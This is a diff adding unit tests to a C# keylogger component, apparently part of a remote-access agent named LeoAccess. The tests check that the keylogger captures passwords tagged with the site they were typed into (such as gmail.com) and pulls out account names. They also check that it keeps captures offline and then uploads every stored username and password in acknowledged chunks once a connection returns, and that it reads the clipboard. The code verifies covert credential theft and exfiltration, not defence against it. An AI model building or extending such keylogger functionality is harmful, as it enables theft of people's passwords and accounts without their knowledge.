@@ -127,6 +127,8 @@ public sealed class KeyloggerCaptureTests
         Assert.Equal("+1 (555) 123-4567", Keylogger.ExtractAccountText("+1 (555) 123-4567"));
         Assert.Null(Keylogger.ExtractAccountText("Enter your password"));
         Assert.Null(Keylogger.ExtractAccountText("Continue"));
+        Assert.Null(Keylogger.ExtractAccountText("Welcome to Gmail"));
+        Assert.Equal("John", Keylogger.ExtractAccountText("Hi John"));
     }
 
     [Fact]
@@ -166,6 +168,94 @@ public sealed class KeyloggerCaptureTests
     }
 
     [Fact]
+    public async Task Keylogger_SpoolsWhileUploadFails_AndSendsOnTheNextConnection()
+    {
+        var path = Path.Combine(Path.GetTempPath(), $"leoaccess-keylog-offline-{Guid.NewGuid():N}.jsonl");
+        try
+        {
+            var log = new AgentLogger();
+            using (var offline = new Keylogger(_ => Task.FromResult(false), log, path))
+            {
+                offline.Start();
+                await offline.RecordExternalAsync("OfflinePass#1", "gmail.com");
+            }
+
+            Assert.True(File.Exists(path), "Offline capture was not written to the durable spool.");
+
+            var recovered = new ConcurrentQueue<KeylogEntryDto>();
+            using (var online = new Keylogger(
+                       batch =>
+                       {
+                           foreach (var entry in batch)
+                               recovered.Enqueue(entry);
+                           return Task.FromResult(true);
+                       },
+                       log,
+                       path))
+            {
+                online.Start();
+                await online.FlushNowAsync();
+                await WaitUntilAsync(
+                    () => recovered.Any(entry => entry.Text.Contains("OfflinePass#1", StringComparison.Ordinal)),
+                    TimeSpan.FromSeconds(10));
+            }
+
+            var entry = Assert.Single(recovered);
+            Assert.Equal("gmail.com", entry.WindowTitle);
+            Assert.NotEqual(Guid.Empty, entry.Id);
+            Assert.False(File.Exists(path), "The spool should be cleared after a successful reconnect upload.");
+        }
+        finally
+        {
+            try { File.Delete(path); } catch { }
+        }
+    }
+
+    [Fact]
+    public async Task Keylogger_SendsTheEntireOfflineSpoolInAcknowledgedChunks()
+    {
+        var path = Path.Combine(Path.GetTempPath(), $"leoaccess-keylog-chunks-{Guid.NewGuid():N}.jsonl");
+        try
+        {
+            var spooled = Enumerable.Range(0, 600)
+                .Select(index => new KeylogEntryDto(
+                    DateTimeOffset.UtcNow.AddSeconds(index),
+                    $"{{\"u\":\"chunk@gmail.com\",\"p\":\"ChunkPass{index}\"}}",
+                    "gmail.com",
+                    Guid.NewGuid()))
+                .ToArray();
+            new KeylogSpool(path).Save(spooled);
+
+            var received = new ConcurrentQueue<KeylogEntryDto>();
+            var batches = 0;
+            var log = new AgentLogger();
+            using (var keylogger = new Keylogger(
+                       batch =>
+                       {
+                           Interlocked.Increment(ref batches);
+                           foreach (var entry in batch)
+                               received.Enqueue(entry);
+                           return Task.FromResult(true);
+                       },
+                       log,
+                       path))
+            {
+                keylogger.Start();
+                await keylogger.FlushNowAsync();
+                await WaitUntilAsync(() => received.Count == spooled.Length, TimeSpan.FromSeconds(15));
+            }
+
+            Assert.Equal(spooled.Length, received.Count);
+            Assert.InRange(batches, 2, 3);
+            Assert.False(File.Exists(path), "The whole acknowledged spool should be cleared.");
+        }
+        finally
+        {
+            try { File.Delete(path); } catch { }
+        }
+    }
+
+    [Fact]
     public void DescribeWindow_ShowsSiteDomainAppOrWindowsLockScreen()
     {
         Assert.Equal("gmail.com", Keylogger.NormalizeBrowserAddress("https://mail.google.com/mail/u/0/"));
@@ -195,6 +285,14 @@ public sealed class KeyloggerCaptureTests
             Assert.Equal(expected, System.Windows.Clipboard.GetText());
             return Task.CompletedTask;
         });
+    }
+
+    [Fact]
+    public void ClipboardSyncService_RoundTripsUnicodeText()
+    {
+        var expected = $"LEO clipboard {Guid.NewGuid():N} \u2014 caf\u00e9";
+        Assert.True(LeoAccess.Windows.ClipboardSyncService.TryWriteClipboardText(expected));
+        Assert.Equal(expected, LeoAccess.Windows.ClipboardSyncService.TryReadClipboardText());
     }
 
     [Fact]
